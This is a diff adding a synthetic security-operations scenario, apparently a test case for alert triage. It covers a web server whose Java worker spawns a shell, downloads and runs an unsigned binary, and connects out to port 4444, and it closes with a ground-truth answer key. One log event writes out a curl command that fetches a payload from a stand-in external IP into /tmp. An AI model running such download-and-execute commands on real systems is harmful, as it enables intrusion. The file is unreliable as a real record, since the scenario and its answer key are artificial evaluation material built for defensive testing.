@@ -1,0 +1,282 @@
+id: ta0002_tp_webserver_lotl_script_exec
+title: Web Server Child Shell Spawning Remote Script Execution
+tactic_id: TA0002
+tactic_name: Execution
+technique_ids:
+- T1059
+pair_id: pair_ta0002_execution
+difficulty: standard
+description: Production web server app-web-07 spawns sh and curl from a java worker under www-data, fetching
+  a remote payload from 198.51.100.120 and executing an unsigned binary in /tmp.
+log_sources:
+- crowdstrike_edr
+- cloudflare_waf
+- linux_auditd
+baseline_handoff:
+  baseline_id: bl_web_worker_child_shell_host
+  baseline_name: Shell/Interpreter Child Processes from Web Workers per Host (1h)
+  entity_type: host
+  entity_value: app-web-07
+  peer_group: prod-web-tier
+  window_start: '2026-12-27T14:00:00Z'
+  window_end: '2026-12-27T14:30:00Z'
+  observed_count: 5
+  baseline_mean: 0.05
+  baseline_stddev: 0.68
+  z_score: 7.28
+  history_days: 60
+  novel_values:
+  - java -> sh -> curl
+  - /tmp/.cache_upd
+  - 198.51.100.120
+  prevalence_pct: 0.0
+  watchlist_tags:
+  - prod-internet-facing
+  - unsigned-tmp-exec
+  prior_alerts_30d: 0
+  recent_suppressions: []
+  summary: app-web-07 java worker spawned interactive shell and curl to external IP 198.51.100.120 (7.28
+    sigma) then executed unsigned /tmp/.cache_upd.
+hunt_brief:
+  hunt_id: hunt_ta0002_tp_01
+  title: Production Web Worker Shell Spawn & Remote Payload Fetch
+  hypothesis: Remote command execution on app-web-07 caused www-data to download and run an unauthorized
+    binary from 198.51.100.120.
+  opening_query: device.hostname="app-web-07" | table timestamp, id, class_uid, actor.user.name, process.parent_process.name,
+    process.name, process.cmd_line
+  window_start: '2026-12-27T14:00:00Z'
+  window_end: '2026-12-27T14:30:00Z'
+  charter_notes: Production web workers run immutable containers/JARs and must never spawn shells or fetch
+    executables from external IPs. All deployments run via svc-deploy.
+  known_memory:
+  - key: prod_web_deploy_policy
+    value: Zero changes scheduled on app-web-07; www-data has no shell execution use cases.
+  pivot_summary: EDR process tree shows java -> sh -> curl fetching from 198.51.100.120 and launching
+    /tmp/.cache_upd with zero deployment change ticket.
+case_handoff:
+  case_id: CASE-2026-0201
+  title: Web Worker Remote Script Execution on app-web-07
+  rule_name: Web Service Spawning Shell & Outbound Payload Fetch
+  initial_severity: critical
+  entities:
+  - type: hostname
+    value: app-web-07
+  - type: user
+    value: www-data
+  - type: ip
+    value: 198.51.100.120
+  trigger_summary: app-web-07 spawned sh/curl from java worker, dropped /tmp/.cache_upd, and executed
+    it.
+  available_soar_actions:
+  - crowdstrike.contain_host
+  - akamai.block_ip
+  - case.add_tag
+  - okta.suspend_user
+  edr_context:
+    binary_signed: false
+    tmp_execution: true
+    change_ticket: null
+    host_role: internet_facing_prod_web
+events:
+- id: ev_ta0002_tp_001
+  time: 1798380250000
+  timestamp: '2026-12-27T14:04:10Z'
+  class_uid: 4002
+  category_uid: 4
+  activity_id: 6
+  status_id: 1
+  severity_id: 3
+  metadata.log_source: cloudflare_waf
+  src_endpoint.ip: 198.51.100.120
+  dst_endpoint.ip: 10.10.3.7
+  dst_endpoint.port: 443
+  http_request.http_method: POST
+  http_request.url.url_string: https://portal.acme-corp.example/api/v1/report/render
+  http_request.user_agent: curl/8.5.0
+  http_response.code: 200
+  disposition_id: 1
+  message: Suspicious POST to /api/v1/report/render containing template expression payload
+- id: ev_ta0002_tp_002
+  time: 1798380252000
+  timestamp: '2026-12-27T14:04:12Z'
+  class_uid: 1007
+  category_uid: 1
+  activity_id: 1
+  status_id: 1
+  severity_id: 5
+  metadata.log_source: crowdstrike_edr
+  device.hostname: app-web-07
+  actor.user.name: www-data
+  process.name: sh
+  process.cmd_line: /bin/sh -c curl -sS http://198.51.100.120/stage.bin -o /tmp/.cache_upd
+  process.parent_process.name: java
+  process.file.path: /bin/sh
+  message: Web worker java spawned /bin/sh running remote download command under www-data
+- id: ev_ta0002_tp_003
+  time: 1798380254000
+  timestamp: '2026-12-27T14:04:14Z'
+  class_uid: 1001
+  category_uid: 1
+  activity_id: 1
+  status_id: 1
+  severity_id: 4
+  metadata.log_source: linux_auditd
+  device.hostname: app-web-07
+  actor.user.name: www-data
+  file.path: /tmp/.cache_upd
+  file.name: .cache_upd
+  process.name: curl
+  message: Hidden executable file created in /tmp by www-data
+- id: ev_ta0002_tp_004
+  time: 1798380256000
+  timestamp: '2026-12-27T14:04:16Z'
+  class_uid: 1007
+  category_uid: 1
+  activity_id: 1
+  status_id: 1
+  severity_id: 5
+  metadata.log_source: crowdstrike_edr
+  device.hostname: app-web-07
+  actor.user.name: www-data
+  process.name: .cache_upd
+  process.cmd_line: /tmp/.cache_upd --daemon
+  process.parent_process.name: sh
+  process.file.path: /tmp/.cache_upd
+  message: Unsigned binary /tmp/.cache_upd launched from /tmp under www-data
+- id: ev_ta0002_tp_005
+  time: 1798380258000
+  timestamp: '2026-12-27T14:04:18Z'
+  class_uid: 4001
+  category_uid: 4
+  activity_id: 1
+  status_id: 1
+  severity_id: 4
+  metadata.log_source: crowdstrike_edr
+  src_endpoint.ip: 10.10.3.7
+  dst_endpoint.ip: 198.51.100.120
+  dst_endpoint.port: 4444
+  device.hostname: app-web-07
+  actor.user.name: www-data
+  traffic.bytes_out: 2840
+  traffic.bytes_in: 9120
+  disposition_id: 1
+  message: Outbound TCP connection from app-web-07 to external IP 198.51.100.120:4444
+- id: ev_ta0002_tp_006
+  time: 1798380360000
+  timestamp: '2026-12-27T14:06:00Z'
+  class_uid: 1007
+  category_uid: 1
+  activity_id: 1
+  status_id: 1
+  severity_id: 1
+  metadata.log_source: crowdstrike_edr
+  device.hostname: app-web-07
+  actor.user.name: nginx
+  process.name: nginx
+  process.cmd_line: 'nginx: worker process'
+  process.parent_process.name: nginx
+  process.file.path: /usr/sbin/nginx
+  message: Routine nginx worker reload check
+- id: ev_ta0002_tp_007
+  time: 1798380555000
+  timestamp: '2026-12-27T14:09:15Z'
+  class_uid: 4002
+  category_uid: 4
+  activity_id: 3
+  status_id: 1
+  severity_id: 1
+  metadata.log_source: cloudflare_waf
+  src_endpoint.ip: 192.0.2.33
+  dst_endpoint.ip: 10.10.3.7
+  dst_endpoint.port: 443
+  http_request.http_method: GET
+  http_request.url.url_string: https://portal.acme-corp.example/dashboard
+  http_request.user_agent: Mozilla/5.0
+  http_response.code: 200
+  disposition_id: 1
+  message: Normal user GET /dashboard
+- id: ev_ta0002_tp_008
+  time: 1798380760000
+  timestamp: '2026-12-27T14:12:40Z'
+  class_uid: 1001
+  category_uid: 1
+  activity_id: 3
+  status_id: 1
+  severity_id: 1
+  metadata.log_source: linux_auditd
+  device.hostname: app-web-07
+  actor.user.name: nginx
+  file.path: /var/log/nginx/access.log
+  file.name: access.log
+  process.name: nginx
+  message: Routine access log append on app-web-07
+- id: ev_ta0002_tp_009
+  time: 1798380965000
+  timestamp: '2026-12-27T14:16:05Z'
+  class_uid: 1007
+  category_uid: 1
+  activity_id: 1
+  status_id: 1
+  severity_id: 1
+  metadata.log_source: crowdstrike_edr
+  device.hostname: app-web-07
+  actor.user.name: prometheus
+  process.name: node_exporter
+  process.cmd_line: /usr/local/bin/node_exporter --web.listen-address=:9100
+  process.parent_process.name: systemd
+  process.file.path: /usr/local/bin/node_exporter
+  message: Routine node_exporter metrics scrape
+- id: ev_ta0002_tp_010
+  time: 1798381233000
+  timestamp: '2026-12-27T14:20:33Z'
+  class_uid: 4002
+  category_uid: 4
+  activity_id: 3
+  status_id: 1
+  severity_id: 1
+  metadata.log_source: cloudflare_waf
+  src_endpoint.ip: 192.0.2.55
+  dst_endpoint.ip: 10.10.3.7
+  dst_endpoint.port: 443
+  http_request.http_method: GET
+  http_request.url.url_string: https://portal.acme-corp.example/static/app.js
+  http_request.user_agent: Mozilla/5.0
+  http_response.code: 200
+  disposition_id: 1
+  message: Routine GET /static/app.js
+- id: ev_ta0002_tp_011
+  time: 1798381512000
+  timestamp: '2026-12-27T14:25:12Z'
+  class_uid: 1007
+  category_uid: 1
+  activity_id: 1
+  status_id: 1
+  severity_id: 1
+  metadata.log_source: crowdstrike_edr
+  device.hostname: app-web-07
+  actor.user.name: root
+  process.name: falcon-sensor
+  process.cmd_line: /opt/CrowdStrike/falcon-sensor
+  process.parent_process.name: systemd
+  process.file.path: /opt/CrowdStrike/falcon-sensor
+  message: Routine CrowdStrike sensor health check
+ground_truth:
+  label: true_positive
+  expected_baseline_decision: escalate
+  acceptable_baseline_decisions:
+  - escalate
+  expected_hunt_verdict: escalated
+  expected_case_disposition: true_positive
+  acceptable_case_dispositions:
+  - true_positive
+  expected_tactic_id: TA0002
+  expected_technique_ids:
+  - T1059
+  primary_entity: app-web-07
+  required_evidence_ids:
+  - ev_ta0002_tp_002
+  - ev_ta0002_tp_004
+  - ev_ta0002_tp_005
+  allow_destructive_soar: true
+  rationale: Production web worker spawned a shell, downloaded an unsigned binary from external IP 198.51.100.120,
+    and established an outbound port 4444 connection; immediate containment needed.
